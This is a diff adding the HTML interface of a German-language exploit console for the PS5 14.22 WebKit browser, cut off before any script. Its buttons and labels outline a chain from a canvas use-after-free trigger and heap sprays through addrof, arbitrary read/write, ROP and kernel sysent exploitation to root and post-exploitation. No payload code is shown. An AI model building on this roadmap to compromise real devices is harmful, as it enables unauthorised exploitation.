@@ -1,0 +1,1881 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>KERLAPSE 14.22 — EXPLOIT CONSOLE V8 + BETA3</title>
+<style>
+:root{--bg-top:#07224d;--bg-bot:#041533;--panel:rgba(9,44,98,.78);--panel-alt:rgba(6,32,74,.88);--panel-deep:rgba(3,17,42,.94);--border:rgba(88,174,255,.36);--border-strong:rgba(56,189,248,.65);--accent:#38bdf8;--accent-2:#60a5fa;--ok:#4ade80;--warn:#fbbf24;--danger:#f87171;--pink:#f472b6;--text:#eef6ff;--muted:#9bc2eb}
+*{box-sizing:border-box}html,body{max-width:100%}
+body{margin:0;min-height:100%;background:linear-gradient(180deg,var(--bg-top) 0%,var(--bg-bot) 100%);color:var(--text);padding:16px;font-family:system-ui,sans-serif}
+.wrap{max-width:1220px;width:100%;margin:auto;display:flex;flex-direction:column;gap:14px}
+.card{background:var(--panel);border:1px solid var(--border);border-radius:12px;padding:16px;box-shadow:0 12px 30px rgba(0,0,0,.38)}
+.card-alt{background:var(--panel-alt);border:1px solid rgba(88,174,255,.28);border-radius:10px;padding:13px}
+.card-pilot{border-left:4px solid var(--pink)}
+h1{font-size:18px;text-transform:uppercase;font-weight:800;letter-spacing:.4px;margin:0}
+h2{font-size:15px;text-transform:uppercase;font-weight:800;margin:0}
+h3{font-size:13px;font-weight:800;margin:0}
+.sub{font-size:12px;color:var(--muted);line-height:1.45;margin:5px 0 0 0}
+.italic-sub{font-style:italic}
+.sec-title{font-size:11px;font-weight:800;letter-spacing:.85px;text-transform:uppercase;color:var(--accent);margin:14px 0 8px 0}
+button,select,input[type=text],input[type=number],textarea,a.ext{font-family:inherit;font-size:12px;color:var(--text);background:rgba(14,68,145,.8);border:1px solid rgba(110,185,255,.45);border-radius:7px;padding:7px 11px}
+button{cursor:pointer}button:hover{background:rgba(25,98,200,.94);border-color:var(--accent)}
+button.active{background:rgba(22,163,74,.35);border-color:var(--ok);color:#dcfce7}
+button.warn{border-color:rgba(251,191,36,.65);color:#fde68a}
+button.danger{border-color:rgba(248,113,113,.65);color:#fecaca}
+button:focus-visible,select:focus-visible,input:focus-visible{outline:2px solid var(--accent);outline-offset:1px}
+.btn-row{display:flex;flex-wrap:wrap;gap:8px;align-items:center}
+.stage-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(360px,100%),1fr));gap:12px}
+.stage-head{display:flex;justify-content:space-between;align-items:center;gap:8px;margin-bottom:6px}
+.pills{display:flex;gap:6px;align-items:center;flex-wrap:wrap;justify-content:flex-end}
+.var-list{display:flex;flex-direction:column;gap:5px;margin:8px 0 10px 0}
+.var-row{display:flex;align-items:flex-start;gap:7px;padding:5px 8px;border-radius:6px;background:rgba(3,16,38,.62);font-size:12px;line-height:1.38}
+.var-row .pill{margin-left:auto;flex:0 0 auto}
+.pill{display:inline-block;padding:2px 8px;border-radius:999px;font-size:11px;font-weight:800;background:rgba(148,163,184,.2);border:1px solid rgba(148,163,184,.45);color:var(--text)}
+.pill.proven{background:rgba(74,222,128,.18);border-color:var(--ok);color:#bbf7d0}
+.pill.risk{background:rgba(251,191,36,.2);border-color:var(--warn);color:#fde68a}
+.pill.info{background:rgba(56,189,248,.18);border-color:var(--accent);color:#bae6fd}
+.pill.neg{background:rgba(248,113,113,.18);border-color:var(--danger);color:#fecaca}
+.meta-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(175px,100%),1fr));gap:10px;margin-top:12px}
+.meta-box{background:var(--panel-alt);border:1px solid rgba(88,174,255,.22);border-radius:8px;padding:8px 10px}
+.meta-k{display:block;font-size:10px;text-transform:uppercase;color:var(--muted);letter-spacing:.5px}
+.meta-v{display:block;margin-top:2px;font-size:13px;font-weight:700;font-family:monospace}
+.bar-row{display:flex;flex-wrap:wrap;gap:12px;align-items:center;margin-top:12px;padding-top:10px;border-top:1px solid rgba(88,174,255,.2);font-size:12px}
+.kv-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(120px,100%),1fr));gap:8px;margin:10px 0}
+.kv-box{background:rgba(3,16,38,.8);border:1px solid rgba(88,174,255,.22);border-radius:7px;padding:7px 9px}
+.kv-k{font-size:10px;color:var(--muted);text-transform:uppercase}
+.kv-v{margin-top:2px;font-size:12px;font-weight:700;font-family:monospace}
+pre.term{margin:0;padding:10px;min-height:170px;max-height:280px;overflow:auto;background:var(--panel-deep);border:1px solid rgba(88,174,255,.28);border-radius:8px;font-family:monospace;font-size:12px;line-height:1.45;color:#bae6fd;white-space:pre-wrap;word-break:break-word}
+pre.term.short{min-height:120px}pre.term.mid{min-height:140px}
+.drawer{margin-top:10px;padding:11px;border-radius:8px;background:var(--panel-deep);border:1px solid var(--border-strong);font-size:12px;line-height:1.5;display:none}
+.drawer.open{display:block}
+.table-scroll{width:100%;overflow-x:auto}
+table.ref-table{width:100%;border-collapse:collapse;margin-top:8px;font-size:12px}
+table.ref-table th,table.ref-table td{border:1px solid rgba(88,174,255,.22);padding:6px 8px;text-align:left;vertical-align:top}
+table.ref-table th{background:rgba(14,68,145,.65);color:#e0f2fe}
+.footer-note{font-size:11px;color:var(--muted);text-align:center;padding:4px 0 12px 0}
+label.field{font-size:12px;color:var(--muted);display:inline-flex;gap:6px;align-items:center}
+#beacon-url{width:min(180px,46vw)}#beacon-payload{width:min(240px,70vw)}#cmd-input{flex:1;min-width:min(220px,100%)}
+input[type=radio]{accent-color:var(--accent);margin-top:2px}
+textarea{width:100%;min-height:58px;background:rgba(3,17,42,.92);resize:vertical}
+a.ext{text-decoration:none;display:inline-block}a.ext:hover{background:rgba(25,98,200,.94);border-color:var(--accent)}
+#bug-form{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(180px,100%),1fr));gap:8px;margin-top:8px}
+#bug-desc{grid-column:1/-1}
+table.ref-table select{padding:4px 6px}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <section class="card" id="sec-header">
+    <div class="stage-head">
+      <h1>KERLAPSE 14.22 — EXPLOIT CONSOLE V8</h1>
+      <span class="pill proven">READY · V8 + BETA3</span>
+    </div>
+    <p class="sub">PS5 FW 14.22 · Beta3-Konsole und V8-Module in einer Datei: Debug, Addrof-Probe, Primitives (BLOCKED), CVE-Abgleich gegen Safari 17.0.</p>
+    <div class="meta-grid">
+      <div class="meta-box"><span class="meta-k">Architect</span><span class="meta-v">Piere (KERNELKATIO)</span></div>
+      <div class="meta-box"><span class="meta-k">Session</span><span class="meta-v" id="meta-session">……</span></div>
+      <div class="meta-box"><span class="meta-k">Uptime</span><span class="meta-v" id="meta-uptime">0s</span></div>
+      <div class="meta-box"><span class="meta-k">Target</span><span class="meta-v">PS5 FW 14.22</span></div>
+    </div>
+    <div class="bar-row">
+      <span>MODE:</span><span class="pill" id="meta-mode">SAFE</span>
+      <label class="field">AUTORESET<select id="sel-autoreset"><option value="OFF">OFF</option><option value="SOFT">SOFT</option><option value="HARD">HARD</option></select></label>
+      <label class="field">TELEMETRY<select id="sel-telemetry"><option value="ON">ON</option><option value="OFF">OFF</option></select></label>
+      <span class="pill" id="kl-ctx-status">VICTIM/ALIAS: INIT...</span>
+      <span class="pill" id="kl-poll-badge">POLLING: OFF</span>
+    </div>
+  </section>
+
+  <section class="card" id="sec-legacy">
+    <h2>KL v4 Legacy Tools — Auto-Tests · Shell/Eval · Old Reclaim</h2>
+    <p class="sub italic-sub">Diagnose-Pfad der alten KL-Werkzeuge. Auto-Tests, manuelles Shell-Polling und Size-Class-Spray schreiben Logs und Beacons.</p>
+    <div class="sec-title">Auto-Tests (TS / TF / TW / TA)</div>
+    <div class="btn-row">
+      <button type="button" id="btn-ts">TS: Spray Only</button>
+      <button type="button" id="btn-tf">TF: Full (Safe Probe)</button>
+      <button type="button" id="btn-tw">TW: Full (Write Probe)</button>
+      <button type="button" id="btn-ta">TA: All Classes (Write)</button>
+    </div>
+    <div class="sec-title">Shell / Eval (Manuell)</div>
+    <div class="btn-row">
+      <button type="button" id="btn-poll-toggle">Shell Polling: OFF</button>
+      <button type="button" id="btn-poll-once">Poll Once</button>
+      <button type="button" id="btn-run-m5-top">Run M5-2w-FIXED</button>
+      <button type="button" id="btn-init-ctx">Init Victim/Alias</button>
+    </div>
+    <div class="btn-row" style="margin-top:8px">
+      <label class="field">URL<input type="text" id="beacon-url" value="/send_result" spellcheck="false"></label>
+      <label class="field">PAYLOAD<input type="text" id="beacon-payload" value="[BEACON-PING] manual_ok" spellcheck="false"></label>
+      <button type="button" id="btn-send-beacon">Send Beacon</button>
+    </div>
+    <div class="sec-title">Old Reclaim / Size Class</div>
+    <div class="btn-row">
+      <select id="legacy-class">
+        <option value="768B_1x1_same">768B_1x1_same</option>
+        <option value="768B_imagedata_16x12">768B_imagedata_16x12</option>
+        <option value="768B_ab">768B_ab</option>
+        <option value="192B_imagedata_8x6">192B_imagedata_8x6</option>
+        <option value="1024B_imagedata_16x16">1024B_imagedata_16x16</option>
+        <option value="4608B_imagedata_24x48">4608B_imagedata_24x48</option>
+        <option value="4352B_ab">4352B_ab</option>
+      </select>
+      <input type="number" id="legacy-count" value="50" min="1" max="5000">
+    </div>
+    <div class="btn-row" style="margin-top:8px">
+      <button type="button" id="btn-old-uaf">1. UAF Trigen (old)</button>
+      <button type="button" id="btn-old-spray">2. Reclaim Spray</button>
+      <button type="button" id="btn-old-probe">3. Probe Safe</button>
+      <button type="button" id="btn-oob-scan">OOB-Scan (Canvas)</button>
+      <button type="button" id="btn-auto-same">Auto Same-Type</button>
+      <button type="button" id="btn-auto-selected">Auto Gewählt</button>
+      <button type="button" id="btn-auto-usv" class="warn">Auto UAF → Spray → Verify</button>
+      <button type="button" id="btn-reset-reload" class="danger">Reset + Reload</button>
+      <button type="button" id="btn-reset-soft">Reset Soft</button>
+    </div>
+  </section>
+
+  <section class="card card-pilot" id="sec-autopilot">
+    <h2>🚀 Master Exploit Chain — Auto-Pilot</h2>
+    <p class="sub">Safe hält Sprays klein. Addrof, ArbRW, VTable, ROP und Syscall bleiben BLOCKED.</p>
+    <div class="btn-row">
+      <button type="button" id="btn-safe-chain" class="active">SAFE-PATH FULL CHAIN (50 Sprays)</button>
+      <button type="button" id="btn-verify-only">VERIFY-ONLY (Stage 1+2+3)</button>
+      <button type="button" id="btn-pilot-usv" class="warn">AUTO UAF → SPRAY → VERIFY</button>
+      <button type="button" id="btn-agg-chain" class="danger">AGGRESSIVE (200 Sprays · OOM RISK)</button>
+      <button type="button" id="btn-reset-all">RESET ALL STAGES</button>
+      <button type="button" id="btn-emergency-reload" class="danger">EMERGENCY RESET (reload)</button>
+    </div>
+  </section>
+
+  <section class="stage-grid" id="sec-stages">
+    <div class="card-alt" id="stage-1">
+      <div class="stage-head"><h3>1 · REAL UAF TRIGGER — bitmaprenderer Reentrancy</h3><span class="pill" id="st1-badge">IDLE</span></div>
+      <p class="sub">Getter während getContext. Kein RIP.</p>
+      <div class="var-list">
+        <label class="var-row"><input type="radio" name="s1v" value="A" checked><span>bitmaprenderer + alpha getter</span><span class="pill proven">PROVEN</span></label>
+        <label class="var-row"><input type="radio" name="s1v" value="B"><span>bitmaprenderer + desynchronized getter</span><span class="pill proven">PROVEN</span></label>
+        <label class="var-row"><input type="radio" name="s1v" value="C"><span>bitmaprenderer + alpha + desync</span><span class="pill info">INFO</span></label>
+        <label class="var-row"><input type="radio" name="s1v" value="D"><span>2d + desync (alter Trigger)</span><span class="pill">LEGACY</span></label>
+      </div>
+      <div class="btn-row">
+        <button type="button" data-run-stage="1">RUN STAGE 1</button>
+        <button type="button" data-auto-stage="1">AUTO STAGE 1</button>
+        <button type="button" data-tail="1">Log tail</button>
+      </div>
+    </div>
+
+    <div class="card-alt" id="stage-2">
+      <div class="stage-head"><h3>2 · SAME-TYPE RECLAIM — Canvas-Spray</h3><span class="pill" id="st2-badge">IDLE</span></div>
+      <p class="sub">Allokiert N Canvas 16×16 plus ArrayBuffer der Size-Class als Scan-Ziel.</p>
+      <div class="btn-row">
+        <select id="s2-class">
+          <option value="768B_1x1_same" selected>Canvas 1x1 768B</option>
+          <option value="768B_imagedata_16x12">ImageData 16x12</option>
+          <option value="768B_ab">ArrayBuffer 768B</option>
+          <option value="192B_imagedata_8x6">ImageData 8x6</option>
+          <option value="1024B_imagedata_16x16">ImageData 16x16</option>
+          <option value="4608B_imagedata_24x48">ImageData 24x48</option>
+          <option value="4352B_ab">ArrayBuffer 4352B</option>
+        </select>
+        <input type="number" id="s2-count" value="50" min="1" max="5000">
+      </div>
+      <div class="var-list">
+        <label class="var-row"><input type="radio" name="s2c" value="50" checked><span>Count 50</span><span class="pill proven">PROVEN</span></label>
+        <label class="var-row"><input type="radio" name="s2c" value="96"><span>Count 96</span><span class="pill proven">PROVEN</span></label>
+        <label class="var-row"><input type="radio" name="s2c" value="100"><span>Count 100</span><span class="pill proven">PROVEN</span></label>
+        <label class="var-row"><input type="radio" name="s2c" value="200"><span>Count 200</span><span class="pill risk">RISK</span></label>
+        <label class="var-row"><input type="radio" name="s2c" value="500"><span>Count 500</span><span class="pill risk">RISK</span></label>
+        <label class="var-row"><input type="radio" name="s2c" value="1000"><span>Count 1000</span><span class="pill risk">RISK</span></label>
+      </div>
+      <div class="btn-row">
+        <button type="button" data-run-stage="2">RUN STAGE 2</button>
+        <button type="button" data-auto-stage="2">AUTO STAGE 2</button>
+        <button type="button" data-tail="2">Log tail</button>
+      </div>
+    </div>
+
+    <div class="card-alt" id="stage-3">
+      <div class="stage-head"><h3>3 · VERIFY REAL UAF — lineWidth Marker</h3><span class="pill" id="st3-badge">IDLE</span></div>
+      <p class="sub">Marker bleibt ein Double im Canvas-State.</p>
+      <div class="var-list">
+        <label class="var-row"><input type="radio" name="s3v" value="A" checked><span>lineWidth 44.44444 read-back</span><span class="pill proven">PROVEN</span></label>
+        <label class="var-row"><input type="radio" name="s3v" value="B"><span>fillStyle marker read-back</span><span class="pill proven">PROVEN</span></label>
+        <label class="var-row"><input type="radio" name="s3v" value="C"><span>globalAlpha marker</span><span class="pill info">INFO</span></label>
+      </div>
+      <div class="btn-row">
+        <button type="button" data-run-stage="3">RUN STAGE 3</button>
+        <button type="button" data-auto-stage="3">AUTO STAGE 3</button>
+        <button type="button" data-tail="3">Log tail</button>
+      </div>
+    </div>
+
+    <div class="card-alt" id="stage-4">
+      <div class="stage-head"><h3>4 · SHARED STATE — victim + alias</h3><span class="pill" id="st4-badge">IDLE</span></div>
+      <p class="sub">Prüft, ob save/restore oder lineWidth von victim auf alias durchschlägt.</p>
+      <div class="btn-row">
+        <label class="field">VICTIM IDX<input type="number" id="s4-victim-idx" value="4"></label>
+        <label class="field">AUTODETECT<select id="s4-autodetect"><option value="ON">ON</option><option value="OFF">OFF</option></select></label>
+      </div>
+      <div class="var-list">
+        <label class="var-row"><input type="radio" name="s4v" value="A" checked><span>save/restore stack independence</span><span class="pill proven">PROVEN</span></label>
+        <label class="var-row"><input type="radio" name="s4v" value="B"><span>lineDash alias compare</span><span class="pill info">INFO</span></label>
+      </div>
+      <div class="btn-row">
+        <button type="button" data-run-stage="4">RUN STAGE 4</button>
+        <button type="button" data-auto-stage="4">AUTO STAGE 4</button>
+        <button type="button" data-tail="4">Log tail</button>
+      </div>
+    </div>
+
+    <div class="card-alt" id="stage-5">
+      <div class="stage-head"><h3>5 · REENTRANCY [RE] & [RE2]</h3><span class="pill" id="st5-badge">IDLE</span></div>
+      <p class="sub">Getter während setLineDash. State-Manipulation, kein Pointer-Leak.</p>
+      <div class="var-list">
+        <label class="var-row"><input type="radio" name="s5v" value="A" checked><span>[RE] setLineDash getter</span><span class="pill info">INFO</span></label>
+        <label class="var-row"><input type="radio" name="s5v" value="B"><span>[RE2] lineWidth inside getter</span><span class="pill info">INFO</span></label>
+        <label class="var-row"><input type="radio" name="s5v" value="C"><span>alpha + desync double getter</span><span class="pill info">INFO</span></label>
+      </div>
+      <div class="btn-row">
+        <button type="button" data-run-stage="5">RUN STAGE 5</button>
+        <button type="button" data-auto-stage="5">AUTO STAGE 5</button>
+        <button type="button" data-tail="5">Log tail</button>
+      </div>
+    </div>
+
+    <div class="card-alt" id="stage-6">
+      <div class="stage-head"><h3>6 · ADDROF / INFO-LEAK</h3><span class="pill" id="st6-badge">IDLE</span></div>
+      <p class="sub">Scan auf pointer-ähnliche Doubles. Ein Treffer wird nur gemeldet, wenn er wirklich im Buffer steht.</p>
+      <div class="btn-row">
+        <label class="field">SAVES<select id="s6-saves"><option value="8">8</option><option value="16">16</option><option value="32">32</option><option value="200" selected>200</option></select></label>
+        <label class="field">SIZES<select id="s6-sizes"><option value="1024">1024</option><option value="2048">2048</option><option value="4096" selected>4096</option><option value="8192">8192</option></select></label>
+        <label class="field">PER<input type="number" id="s6-persize" value="8" min="1" max="64"></label>
+      </div>
+      <div class="var-list">
+        <label class="var-row"><input type="radio" name="s6v" value="A" checked><span>stateStackLeak</span><span class="pill info">INFO</span></label>
+        <label class="var-row"><input type="radio" name="s6v" value="B"><span>scanVisible doubles</span><span class="pill info">INFO</span></label>
+        <label class="var-row"><input type="radio" name="s6v" value="C"><span>writeProbe marker</span><span class="pill info">INFO</span></label>
+        <label class="var-row"><input type="radio" name="s6v" value="D"><span>combined probe</span><span class="pill risk">RISK</span></label>
+      </div>
+      <div class="btn-row">
+        <button type="button" data-run-stage="6">RUN STAGE 6</button>
+        <button type="button" data-auto-stage="6">AUTO STAGE 6</button>
+        <button type="button" data-tail="6">Log tail</button>
+      </div>
+    </div>
+
+    <div class="card-alt" id="stage-7">
+      <div class="stage-head"><h3>7 · KERNEL EXPLOITATION — Sysent Table</h3><span class="pills"><span class="pill info">INFO</span><span class="pill" id="st7-badge">IDLE</span></span></div>
+      <p class="sub">Info-Pfad. Sysent-Adresse ist Referenz, wird nicht geschrieben.</p>
+      <div class="btn-row">
+        <button type="button" id="btn-arsenal-log">Kernel Arsenal loggen</button>
+        <button type="button" data-auto-stage="7">AUTO STAGE 7</button>
+        <button type="button" id="btn-rop-preview">ROP-Chain Preview</button>
+      </div>
+    </div>
+
+    <div class="card-alt" id="stage-8">
+      <div class="stage-head"><h3>8 · POST-EXPLOITATION — ucred → Root → kstuff/FPKG</h3><span class="pill" id="st8-badge">IDLE</span></div>
+      <p class="sub">Post-Info only.</p>
+      <div class="btn-row">
+        <button type="button" id="btn-post-info">Post-Exploit Info</button>
+        <button type="button" data-auto-stage="8">AUTO STAGE 8</button>
+      </div>
+    </div>
+  </section>
+
+  <section class="card card-pilot" id="sec-debug">
+    <div class="stage-head"><h2>💗 KERLAPSE DEBUG ❤️</h2><span class="pills"><span class="pill" id="dbg-status">IDLE</span><span class="pill info" id="dbg-count">0 LINES</span></span></div>
+    <p class="sub italic-sub">Alle Befehle aus Notiz 15.12.2026.</p>
+    <div class="sec-title">Standard-Sequenz (§4)</div>
+    <div class="btn-row">
+      <button type="button" onclick="KerlapseDebug.run('trigger_uaf_real')">trigger_uaf_real</button>
+      <button type="button" onclick="KerlapseDebug.run('verify_spray_50')">verify_spray_50</button>
+      <button type="button" onclick="KerlapseDebug.run('verify_post_read')">verify_post_read</button>
+      <button type="button" onclick="KerlapseDebug.run('verify_pre_read')">verify_pre_read</button>
+      <button type="button" onclick="KerlapseDebug.runJS('VICTIM_SET')">VICTIM_SET</button>
+    </div>
+    <div class="sec-title">Raw Eval Tests (§5)</div>
+    <div class="btn-row">
+      <button type="button" onclick="KerlapseDebug.runJS('SH')">SH</button>
+      <button type="button" onclick="KerlapseDebug.runJS('V96')">V96</button>
+      <button type="button" onclick="KerlapseDebug.runJS('SSR')">SSR</button>
+    </div>
+    <div class="sec-title">Cross-Type (§6)</div>
+    <div class="btn-row">
+      <button type="button" onclick="KerlapseDebug.runJS('PRE15')">PRE15</button>
+      <button type="button" onclick="KerlapseDebug.runJS('BRX3')">BRX3</button>
+      <button type="button" onclick="KerlapseDebug.runJS('IMD')">IMD</button>
+      <button type="button" onclick="KerlapseDebug.runJS('P2D')">P2D</button>
+      <button type="button" onclick="KerlapseDebug.runJS('LDA')">LDA</button>
+      <button type="button" onclick="KerlapseDebug.runJS('LWR')">LWR</button>
+    </div>
+    <div class="sec-title">Reentrancy (§7)</div>
+    <div class="btn-row">
+      <button type="button" class="warn" onclick="KerlapseDebug.runJS('RE')">RE</button>
+      <button type="button" class="warn" onclick="KerlapseDebug.runJS('RE2')">RE2</button>
+    </div>
+    <div class="sec-title">stateStackLeak (§8)</div>
+    <div class="btn-row">
+      <button type="button" onclick="KerlapseDebug.run('stateStackLeak',[8])">stateStackLeak(8)</button>
+      <button type="button" onclick="KerlapseDebug.run('stateStackLeak',[16])">stateStackLeak(16)</button>
+      <button type="button" onclick="KerlapseDebug.run('stateStackLeak',[32])">stateStackLeak(32)</button>
+      <button type="button" onclick="KerlapseDebug.run('stateStackLeak',[200])">stateStackLeak(200)</button>
+    </div>
+    <div class="sec-title">Diagnose (§9)</div>
+    <div class="btn-row">
+      <button type="button" onclick="KerlapseDebug.run('classes')">classes</button>
+      <button type="button" onclick="KerlapseDebug.run('victimIdx')">victimIdx</button>
+      <button type="button" onclick="KerlapseDebug.run('state',['alias'])">state alias</button>
+      <button type="button" onclick="KerlapseDebug.run('state',[4])">state 4</button>
+      <button type="button" onclick="KerlapseDebug.run('log_tail',[20])">log_tail 20</button>
+      <button type="button" onclick="KerlapseDebug.run('log_clear')">log_clear</button>
+      <button type="button" onclick="KerlapseDebug.run('alias_exists')">alias_exists</button>
+      <button type="button" onclick="KerlapseDebug.run('spray_len')">spray_len</button>
+      <button type="button" onclick="KerlapseDebug.run('p2i',[1.5])">p2i 1.5</button>
+      <button type="button" onclick="KerlapseDebug.run('i2p',[12345])">i2p 12345</button>
+      <button type="button" onclick="KerlapseDebug.run('isPointerLike',[1.5e11])">isPointerLike 1.5e11</button>
+    </div>
+    <div class="sec-title">WebGL</div>
+    <div class="btn-row">
+      <button type="button" onclick="KerlapseDebug.run('webgl_probe')">webgl_probe</button>
+      <button type="button" onclick="KerlapseDebug.run('webgl_diag')">webgl_diag</button>
+      <button type="button" class="warn" onclick="KerlapseDebug.runAll()">runAll</button>
+    </div>
+    <pre class="term short" id="dbg-term" style="margin-top:10px"></pre>
+  </section>
+
+  <section class="card" id="sec-addrof">
+    <div class="stage-head"><h2>🎯 ADDROF PROBE</h2><span class="pill" id="ar-status">IDLE</span></div>
+    <p class="sub italic-sub">Ehrliches Probing: jede Strategie scannt nur, was der Canvas-State wirklich hergibt.</p>
+    <div class="btn-row">
+      <button type="button" class="warn" id="btn-ar-all">RUN ALL PROBES</button>
+      <button type="button" id="btn-ar-diag">Diagnostics</button>
+      <button type="button" id="btn-ar-clear">Clear</button>
+    </div>
+    <div class="btn-row" style="margin-top:8px">
+      <button type="button" id="btn-ar-s1">S1 marker_propagation</button>
+      <button type="button" id="btn-ar-s2">S2 typed_array_length</button>
+      <button type="button" id="btn-ar-s3">S3 reentrancy_leak</button>
+      <button type="button" id="btn-ar-s4">S4 ab_pointer_scan</button>
+      <button type="button" id="btn-ar-s5">S5 state_stack_leak</button>
+    </div>
+    <pre class="term short" id="ar-term" style="margin-top:10px"></pre>
+  </section>
+
+  <section class="card" id="sec-primitives">
+    <div class="stage-head"><h2>🔧 EXPLOIT PRIMITIVES — Addrof / ArbRW / Vtable / ROP / Syscall</h2><span class="pill neg" id="prim-status">BLOCKED</span></div>
+    <p class="sub italic-sub">Jede Funktion gibt BLOCKED zurück, solange die Vorbedingungen fehlen, sonst NOT_IMPLEMENTED.</p>
+    <div class="btn-row">
+      <button type="button" class="warn" id="btn-prim-all">CHECK ALL PRECONDITIONS</button>
+      <button type="button" id="btn-prim-dep">Dependency Chain</button>
+      <button type="button" id="btn-prim-pat">Real Addrof Patterns</button>
+      <button type="button" class="warn" id="btn-prim-gad">Validate Kernel-Arsenal</button>
+    </div>
+    <div class="sec-title">Addrof</div>
+    <div class="btn-row">
+      <button type="button" id="btn-addrof-alias">addrof(alias)</button>
+      <button type="button" id="btn-addrof-victim">addrof(victim)</button>
+      <button type="button" id="btn-addrof-pre">addrofPrecheck</button>
+    </div>
+    <div class="sec-title">Arbitrary Read / Write</div>
+    <div class="btn-row">
+      <button type="button" id="btn-arb-read">arbRead64(0x12a7920)</button>
+      <button type="button" id="btn-arb-write">arbWrite64(0x12a7920, 0xdeadbeef)</button>
+      <button type="button" id="btn-arb-pre">arbRWPrecheck</button>
+    </div>
+    <div class="sec-title">VTable / ROP / Syscall</div>
+    <div class="btn-row">
+      <button type="button" id="btn-vt">vtableHijack</button>
+      <button type="button" id="btn-vt-pre">vtablePrecheck</button>
+      <button type="button" id="btn-rop-pre">ropPrecheck</button>
+      <button type="button" id="btn-sys-pre">syscallPrecheck</button>
+    </div>
+    <pre class="term mid" id="prim-term" style="margin-top:10px"></pre>
+  </section>
+
+  <section class="card" id="sec-m5">
+    <div class="stage-head"><h2>DIAGNOSTIC M5-2w — Read-Back</h2><span class="pill info">INFO</span></div>
+    <p class="sub">M5-2w Erkenntnis: ok_m5_2w und [1,2,3,255,0,0,0,0] bedeuten keinen Crash.</p>
+    <div class="btn-row">
+      <button type="button" id="btn-m5-diag">RUN M5-2w DIAG</button>
+      <button type="button" id="btn-m5-16b">AUTO M5-2w + 16B</button>
+      <button type="button" data-tail="M5">Log tail</button>
+    </div>
+  </section>
+
+  <section class="card" id="sec-bugs">
+    <div class="stage-head"><h2>CVE-ABGLEICH — Fix-Version vs. PS5-WebKit</h2><span class="pill info" id="bug-count">0</span></div>
+    <p class="sub">Baseline: Safari 17.0 (PS5-Annahme). 605.1.15 ist eingefroren und sagt nichts über den echten WebKit-Stand.</p>
+    <div class="kv-grid">
+      <div class="kv-box"><div class="kv-k">PS5-Annahme</div><div class="kv-v">Safari 17.0</div></div>
+      <div class="kv-box"><div class="kv-k">UA WebKit</div><div class="kv-v">605.1.15</div></div>
+      <div class="kv-box"><div class="kv-k">Dieser Tab</div><div class="kv-v" id="bug-ua-live">…</div></div>
+      <div class="kv-box"><div class="kv-k">Speicher</div><div class="kv-v">kerlapse_v8_bugs</div></div>
+    </div>
+    <div class="sec-title">Quellen für CVE-Daten</div>
+    <div class="btn-row">
+      <a class="ext" href="https://webkitgtk.org/security.html" target="_blank" rel="noopener">WebKitGTK Advisories</a>
+      <a class="ext" href="https://support.apple.com/HT201222" target="_blank" rel="noopener">Apple Security Releases</a>
+      <a class="ext" href="https://nvd.nist.gov/vuln/search" target="_blank" rel="noopener">NVD</a>
+      <a class="ext" href="https://github.com/WebKit/WebKit/security/advisories" target="_blank" rel="noopener">WebKit Advisories</a>
+    </div>
+    <div class="sec-title">Neuer CVE</div>
+    <div id="bug-form">
+      <input type="text" id="bug-id" placeholder="CVE-ID" spellcheck="false" autocomplete="off">
+      <input type="text" id="bug-comp" placeholder="Component" spellcheck="false" autocomplete="off">
+      <input type="text" id="bug-fix" placeholder="Fix-Version, z.B. Safari 17.4" spellcheck="false" autocomplete="off">
+      <input type="text" id="bug-poc" placeholder="PoC-URL (nur Referenz, wird nicht geladen)" spellcheck="false" autocomplete="off">
+      <textarea id="bug-desc" placeholder="Description"></textarea>
+    </div>
+    <div class="btn-row" style="margin-top:8px">
+      <button type="button" id="btn-bug-save">Speichern</button>
+      <button type="button" id="btn-bug-export">Export JSON</button>
+      <button type="button" id="btn-bug-import">Import JSON</button>
+      <input type="file" id="bug-import-file" accept="application/json,.json" hidden>
+    </div>
+    <div class="table-scroll">
+      <table class="ref-table" id="bug-table">
+        <thead><tr><th>CVE</th><th>Component</th><th>Description</th><th>Fix</th><th>gegen 17.0</th><th>Status</th><th></th></tr></thead>
+        <tbody id="bug-tbody"></tbody>
+      </table>
+    </div>
+    <p class="sub">TEST sendet nur [BUGTEST] an /send_result. Die PoC-URL wird nicht geholt und nicht ausgeführt.</p>
+  </section>
+
+  <section class="card" id="sec-cve-scanner">
+    <div class="stage-head"><h2>CVE POC SCANNER</h2><span class="pill" id="scan-status">IDLE</span></div>
+    <p class="sub italic-sub">CVE aus der Registry wählen. PoC-URL wird nur nachgeschlagen. Der Quelltext wird nicht ausgeführt.</p>
+    <div class="btn-row" style="margin-top:10px">
+      <label class="field">CVE:<select id="scan-cve-select" style="flex:1;min-width:240px"></select></label>
+      <button type="button" id="scan-refresh-list">Liste neu laden</button>
+    </div>
+    <div class="btn-row" style="margin-top:8px">
+      <button type="button" id="scan-one-btn" class="warn">DIESE CVE PRÜFEN</button>
+      <button type="button" id="scan-all-btn" class="warn">ALLE CVEs PRÜFEN</button>
+      <button type="button" id="scan-stop-btn" class="danger">STOP</button>
+      <button type="button" id="scan-clear-btn">Ergebnisse leeren</button>
+    </div>
+    <div class="btn-row" style="margin-top:8px">
+      <label class="field">DELAY (ms)<input type="number" id="scan-delay" value="2000" min="500" max="10000"></label>
+      <label class="field">AUTO-FETCH NVD<select id="scan-autofetch"><option value="ON">ON</option><option value="OFF">OFF</option></select></label>
+    </div>
+    <div id="scan-progress" style="margin-top:8px;font-size:11px;color:var(--muted)">Ready.</div>
+    <pre class="term short" id="scan-term" style="margin-top:8px;min-height:100px"></pre>
+    <div class="stage-head" style="margin-top:10px"><h3 style="font-size:12px;color:var(--muted)">SCAN RESULTS</h3><span class="pill info" id="scan-result-count">0</span></div>
+    <div id="scan-results-table" style="max-height:200px;overflow:auto"></div>
+  </section>
+
+  <section class="card" id="sec-lab">
+    <div class="stage-head"><h2>TESTZENTRUM — DIAGNOSE</h2><span class="pill info" id="lab-status">IDLE</span></div>
+    <p class="sub">Messungen nur in diesem Tab. Primitive bleiben BLOCKED.</p>
+    <div class="btn-row" style="margin-top:10px">
+      <button type="button" id="btn-lab-features">API-Inventar</button>
